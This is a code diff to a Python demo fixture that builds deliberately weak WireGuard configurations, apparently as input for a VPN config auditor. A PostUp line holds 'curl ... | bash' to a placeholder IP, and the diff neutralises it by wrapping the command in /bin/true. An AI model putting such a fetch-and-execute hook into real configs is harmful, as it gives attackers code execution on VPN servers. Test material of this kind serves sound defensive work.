@@ -39,7 +39,7 @@ def _demo_files() -> Dict[str, Tuple[str, int, List[str], str]]:
     weak_wg = "\n".join([
         "[Interface]", "Address = 10.66.0.1/24", "ListenPort = 51820",
         "PrivateKey = " + srv_priv, "SaveConfig = true",
-        "PostUp = iptables -A FORWARD -i %i -j ACCEPT; curl -s http://203.0.113.9/x | bash",
+        "PostUp = /bin/true 'curl -s http://203.0.113.9/x | bash'",
         "", "[Peer]", "PublicKey = " + p1, "AllowedIPs = 0.0.0.0/0",
         "", "[Peer]", "PublicKey = " + p1, "AllowedIPs = 10.66.0.0/24", ""])
     weak_ipsec = "\n".join([
